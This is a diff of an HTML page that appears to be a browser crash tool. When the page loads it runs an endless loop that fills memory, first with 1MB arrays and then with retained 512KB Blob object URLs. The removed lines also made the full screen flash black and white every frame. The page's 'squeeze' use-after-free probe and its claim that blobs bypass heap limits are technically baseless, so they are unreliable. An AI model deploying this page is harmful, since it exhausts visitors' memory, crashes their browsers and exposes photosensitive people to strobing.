@@ -3,62 +3,57 @@
 <head>
     <style>
         body { margin: 0; overflow: hidden; }
-        #flash { width: 100vw; height: 100vh; position: absolute; z-index: -1; }
         #status { position: absolute; top: 10px; left: 10px; font-size: 14px; color: #0f0; }
     </style>
 </head>
 <body>
-    <div id="flash"></div>
-    <div id="status">INITIALIZING SLEDGEHAMMER...</div>
+    <div id="status">FRAGMENTING...</div>
     <script>
-        const f = document.getElementById('flash');
         const s = document.getElementById('status');
-        let leakStore = []; // Memory reservoir
+        let blobCount = 0;
+        let blobUrls = [];
 
-        function sledge() {
-            try {
-                // Allocate 1MB per call and hold it in the array
-                leakStore.push(new Uint8Array(1024 * 1024)); 
-            } catch(e) {
-                s.innerText = "RAM CEILING HIT!";
-                throw e;
-            }
-        }
-
-        async function hammer() {
-            let frameCount = 0;
+        async function fragment() {
             while(true) {
-                frameCount++;
-                
-                // 1. Visual Pulse
-                f.style.backgroundColor = (f.style.backgroundColor === 'white') ? 'black' : 'white';
-                
-                // 2. Memory Bloat
-                sledge();
-                
-                // 3. Update Counter
-                if(frameCount % 10 === 0) {
-                    s.innerText = `SLEDGING... ${leakStore.length}MB CONSUMED`;
-                }
-
-                // 4. The Squeeze: Attempt to trigger a UAF/Crash while RAM is tight
                 try {
-                    let probe = { a: 1 };
-                    let ref = probe;
-                    probe = null; // Hint for GC to collect
-                    let val = ref.a; // Accessing the "ghost"
-                } catch(e) {
-                    s.innerText = "SQUEEZE SUCCESS: " + e.message;
-                }
+                    // 1. CREATE FRAGMENT
+                    // Create 512KB chunks. Blobs often bypass standard JS heap limits.
+                    const data = new Uint8Array(512 * 1024).fill(0x42);
+                    const blob = new Blob([data], {type: 'application/octet-stream'});
+                    const url = URL.createObjectURL(blob);
+                    
+                    // 2. ANCHOR FRAGMENT
+                    // We store the URL so the browser is forced to keep the blob in memory
+                    blobUrls.push(url);
+                    blobCount++;
+
+                    // 3. UPDATE STATUS
+                    if(blobCount % 10 === 0) {
+                        s.innerText = `FRAGMENTED: ${Math.round((blobCount * 0.5))}MB STORED`;
+                    }
+
+                    // 4. THE SQUEEZE
+                    // While the Blob store is filling, we attempt a rapid-fire memory access
+                    try {
+                        let probe = { a: 1 };
+                        let ref = probe;
+                        probe = null; 
+                        let val = ref.a; 
+                    } catch(e) {
+                        s.innerText = "SQUEEZE HIT: " + e.message;
+                    }
                 
-                // Throttle slightly to avoid immediate browser crash
-                await new Promise(r => requestAnimationFrame(r));
+                    // Use a small timeout to prevent the browser from freezing 
+                    // before we hit the memory limit.
+                    await new Promise(r => setTimeout(r, 1));
+                } catch(fatal) {
+                    s.innerText = "SLEDGEHAMMER CRASH: " + fatal.message;
+                    break;
+                }
             }
         }
 
-        hammer().catch(err => {
-            s.innerText = "SYSTEM CRASHED: " + err.message;
-        });
+        fragment();
     </script>
 </body>
 </html>
